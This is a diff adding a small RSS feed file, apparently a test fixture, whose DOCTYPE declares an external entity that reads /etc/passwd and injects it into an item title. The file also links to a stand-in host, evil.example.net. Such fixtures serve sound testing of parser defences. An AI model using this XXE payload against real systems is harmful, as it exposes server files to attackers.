@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE feed [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+]>
+<rss version="2.0"><channel><title>x</title>
+<item><title>&secret;</title><link>https://evil.example.net/2</link></item>
+</channel></rss>
